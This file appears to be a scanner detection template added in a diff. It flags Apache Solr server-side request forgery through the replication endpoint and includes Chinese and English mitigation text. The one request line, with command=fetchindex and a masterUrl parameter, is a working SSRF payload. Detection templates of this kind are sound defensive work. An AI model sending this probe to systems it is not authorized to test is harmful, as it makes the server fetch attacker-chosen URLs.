@@ -1,0 +1,70 @@
+Id:
+VulnIde: 'vuln-Tss-7837'
+Name: 'apache-solr-ssrf'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/solr/db/replication?command=fetchindex&masterUrl=http://127.0.0.1&wt=json&httpBasicAuthUser=&httpBasicAuthPassword='
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: 'nuclei 语料路径请求（已归一化）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      Solr Admin
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: contains_any
+    Content: |-
+      200
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-918'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】apache-solr-ssrf
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-19589），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：7,4,c,m,s,,,s,q
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-19589）
+Solution: |-
+  限制服务端可访问的目标与协议，禁用 file/gopher 等危险协议，出口侧限制主动外连。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=119589
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: apache-solr-ssrf
+    Description: |
+      【语料描述】apache-solr-ssrf
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-19589），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：7,4,c,m,s,,,s,q
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-19589）
+    Solution: |
+      限制服务端可访问的目标与协议，禁用 file/gopher 等危险协议，出口侧限制主动外连。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: apache-solr-ssrf
+    Description: |
+      [Corpus] apache-solr-ssrf (xsssql aid-19589). Converted from a nuclei-format POC attached to the article; 1 normalized request step(s) and 2 matcher rule(s). Tags: 7,4,c,m,s,,,s,q.
+    Solution: |
+      Restrict server-side destinations and protocols, block dangerous schemes such as file/gopher, and limit outbound egress.
+    AffectedProducts: ""
